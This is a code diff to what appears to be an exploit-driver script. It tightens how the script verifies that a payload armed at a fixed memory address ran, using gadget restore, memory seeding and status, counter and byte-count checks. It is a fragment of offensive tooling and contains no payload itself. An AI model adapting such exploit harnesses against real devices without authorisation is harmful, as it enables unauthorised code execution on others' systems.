@@ -204,7 +204,11 @@ def main() -> int:
             if not restore_and_verify(): return _fail(f"R{ri} gadget restore failed", 1)
             blk = rd(BUF_OFF + 0x20)
             if blk is None: return _fail(f"R{ri} counter read failed", 3)
-            seeded = [COUNTER_SEED] + blk[1:]
+            # Seed the counter AND CLEAR the status/count words (+0x24/+0x28/+0x2C): the
+            # payload writes status=1 LAST on this round's own success path and never reads
+            # these words, so clearing them is inert to the payload while making a stale
+            # prior-round success block unrepresentable.
+            seeded = [COUNTER_SEED, 0, 0, 0]
             if not wr(BUF_OFF + 0x20, seeded) or rd(BUF_OFF + 0x20) != seeded: return _fail(f"R{ri} seed failed", 3)
             if not arm(0x40E4EF10, ZP_WORKER): return _fail(f"R{ri} payload arm failed", 1)
             code_, _p, _d = io.cmd_data(0x1008, [chosen])
@@ -214,11 +218,19 @@ def main() -> int:
             # (The driver was previously reading BUF_OFF's block and indexing [3] — the WRONG
             # address, reading untouched memory; the payload writes its layout at +0x18..+0x38.)
             _st_blk = rd(BUF_OFF + 0x20)
+            _ctr = _st_blk[0] if _st_blk is not None else None
             _status = _st_blk[1] if _st_blk is not None else None
-            if _status is None or _status != 1:
+            _count = _st_blk[2] if _st_blk is not None else None
+            # Acceptance requires ALL of: the payload entered this round (the counter
+            # advanced past the seed), the success status, and the payload's own byte
+            # count == the declared total. The status word was cleared at seed time, so
+            # a stale prior-round success cannot read as fresh.
+            if _status != 1 or _ctr == COUNTER_SEED or _count != total:
                 restore_and_verify()
-                _st = f"{_status:#x}" if _status is not None else "unreadable"
-                print(f"R{ri} REFUSED (status {_st}) - descriptor/table mismatch; stopping (INCONCLUSIVE)")
+                _st = "unreadable" if _status is None else f"{_status:#x}"
+                _c = "?" if _ctr is None else f"{_ctr:#x}"
+                _n = "?" if _count is None else f"{_count:#x}"
+                print(f"R{ri} REFUSED/STALE (status {_st}, counter {_c}, count {_n}) - stopping (INCONCLUSIVE)")
                 if _st_blk is not None:
                     print(f"  R{ri} block@+0x20: {[f'{w:#010x}' for w in _st_blk]}")
                 return 3
